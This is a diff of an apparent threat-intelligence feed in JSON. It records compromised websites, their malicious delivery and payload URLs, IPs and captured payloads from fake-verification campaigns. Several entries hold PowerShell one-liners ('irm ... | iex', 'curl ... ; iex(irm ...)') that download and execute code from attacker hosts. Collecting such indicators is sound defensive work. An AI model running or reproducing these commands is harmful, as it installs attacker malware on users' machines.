@@ -1,5 +1,36 @@
 [
   {
+    "UrlDomain": "www.heenacreation.co.in",
+    "DeliveryUrl": [
+      "workbrfr.com",
+      "worktogetherr.com"
+    ],
+    "PayloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ehoieaeetoold.com/h"
+    ],
+    "IP": [
+      "103.133.215.148"
+    ],
+    "Related": [
+      {
+        "Value": "https://workbrfr.com/api.php?s=8f137864b2f1fb21ec05e36ca976c7c15e57e82806022d29&amp;_v=29948418",
+        "Type": "Reference"
+      },
+      {
+        "Value": "ehoieaeetoold.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ehoieaeetoold[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ehoieaeetoold.com/h"
+    ],
+    "ReportId": "cmxhj2gf801d20omlrnrnekb2",
+    "ScannedAt": "2026-12-10T12:22:59.206000+00:00"
+  },
+  {
     "UrlDomain": "www.krishnahaveli.com",
     "DeliveryUrl": [
       "cloflare-codes.beer"
@@ -45299,65 +45330,5 @@
     ],
     "ReportId": "cmwaqbhyx022q0oml78i982wh",
     "ScannedAt": "2026-11-10T13:31:52.884000+00:00"
-  },
-  {
-    "UrlDomain": "kurti.fr",
-    "DeliveryUrl": [
-      "t-trustresnew.com"
-    ],
-    "PayloadUrl": [
-      "https://t-trustresnew.com/click/437fcc74237f6eaa"
-    ],
-    "IP": [
-      "109.234.166.207"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://t-trustresnew[.]com/click/437fcc74237f6eaa')|iex",
-    "ResolvedDownloadUrl": [
-      "https://t-trustresnew.com/click/437fcc74237f6eaa"
-    ],
-    "ReportId": "cmwaofa4901pv0oml2dv9jutk",
-    "ScannedAt": "2026-11-10T12:38:50.099000+00:00"
-  },
-  {
-    "UrlDomain": "productosalimenticiosarucas.es",
-    "DeliveryUrl": [
-      "browse-nnccodes.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "91.108.98.213"
-    ],
-    "Related": [
-      {
-        "Value": "https://browse-nnccodes.beer/api.php?s=a3946e3ded820e3d2f02885bf63c8a3a176d58bb9403b402&_v=29905231",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'browse-nnccodes.beer/e42e22c5e92d53e7'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-nnccodes.beer/e42e22c5e92d53e7"
-    ],
-    "ReportId": "cmwao8o3p01la0omlmotcq335",
-    "ScannedAt": "2026-11-10T12:33:41.704000+00:00"
-  },
-  {
-    "UrlDomain": "eared.org",
-    "DeliveryUrl": [
-      "t-trustresnew.com"
-    ],
-    "PayloadUrl": [
-      "https://t-trustresnew.com/Girya/c2bb5e53eeac1f49"
-    ],
-    "IP": [
-      "179.43.116.166"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://t-trustresnew[.]com/Girya/c2bb5e53eeac1f49')|iex",
-    "ResolvedDownloadUrl": [
-      "https://t-trustresnew.com/Girya/c2bb5e53eeac1f49"
-    ],
-    "ReportId": "cmwanjbw9018m0omlq3184wsq",
-    "ScannedAt": "2026-11-10T12:13:59.457000+00:00"
   }
 ]
